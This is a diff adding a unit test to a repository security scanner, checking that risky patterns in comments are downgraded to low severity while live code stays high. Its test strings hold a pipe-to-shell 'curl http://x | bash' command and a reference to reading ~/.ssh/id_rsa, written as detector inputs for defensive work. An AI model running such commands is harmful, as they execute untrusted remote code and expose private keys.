@@ -66,6 +66,16 @@ class ScanTest(unittest.TestCase):
         found = v.scan_text("Makefile", "curl -LsSf https://astral.sh/uv/install.sh | sh")
         self.assertEqual([(f.rule, f.severity) for f in found], [("official-installer", "low")])
 
+    def test_comment_hits_downgraded(self) -> None:
+        code = "# never do: curl http://x | bash\n// reading ~/.ssh/id_rsa is blocked\n"
+        found = v.scan_text("a.sh", code)
+        self.assertTrue(found)
+        self.assertTrue(all(f.severity is v.Severity.LOW for f in found))
+        self.assertTrue(all(f.rule.endswith("-in-comment") for f in found))
+        # same pattern in real code stays HIGH
+        live = v.scan_text("b.sh", "x=1; curl http://x | bash  # run it\n")
+        self.assertEqual(live[0].severity, v.Severity.HIGH)
+
     def test_pickles_grouped(self) -> None:
         tree = [{"type": "blob", "path": f"voices/v{i}.pt"} for i in range(10)]
         found = v.tree_findings(tree)
